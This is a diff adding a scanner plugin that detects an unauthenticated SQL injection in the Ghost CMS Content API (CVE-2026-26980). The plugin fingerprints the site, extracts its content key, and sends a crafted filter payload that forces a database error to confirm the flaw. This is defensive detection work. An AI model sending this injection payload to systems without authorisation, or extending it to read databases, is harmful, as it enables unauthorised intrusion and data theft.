@@ -1,0 +1,93 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "GhostCMS_CVE_2026_26980"
+  author: "mahajansanjay"
+  version: "1.2"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-26980"
+  }
+  severity: CRITICAL
+  title: "Ghost CMS Content API SQL Injection (CVE-2026-26980)"
+  description: "Ghost CMS versions 3.24.0 through 6.19.0 contain an unauthenticated SQL injection vulnerability in the public Content API. An unauthenticated remote attacker can exploit this flaw via crafted query parameters in endpoints such as /ghost/api/content/posts/ to perform arbitrary reads from the underlying database."
+  recommendation: "Upgrade Ghost CMS to version 6.19.1 or later immediately."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-26980"
+  }
+  related_id: {
+    publisher: "PROJECTDISCOVERY"
+    value: "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2026/CVE-2026-26980.yaml"
+  }
+}
+
+config: {
+  debug: true
+}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "fingerprint_ghost"
+  http_request: {
+    method: GET
+    uri: "/"
+    response: {
+      http_status: 200
+      extract_any: {
+        patterns: [
+          {
+            variable_name: "content_key"
+            regexp: 'data-key="([a-f0-9]+)"'
+            from_body: {}
+          }
+        ]
+      }
+      expect_any: {
+        conditions: [
+          { body: {} contains: "Ghost" }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "test_content_api_sqli"
+  http_request: {
+    method: GET
+    uri: "/ghost/api/content/posts/?key={{ content_key }}&limit=1&filter=slug:[%27||CASE+WHEN+1=0+THEN+0+ELSE+EXP(710)+END||%27,coming-soon]"
+    response: {
+      http_status: 500
+      expect_any: {
+        conditions: [
+          { body: {} contains: "InternalServerError" },
+          { body: {} contains: "UNEXPECTED_ERROR" }
+        ]
+      }
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  actions: [
+    "fingerprint_ghost",
+    "test_content_api_sqli"
+  ]
+}
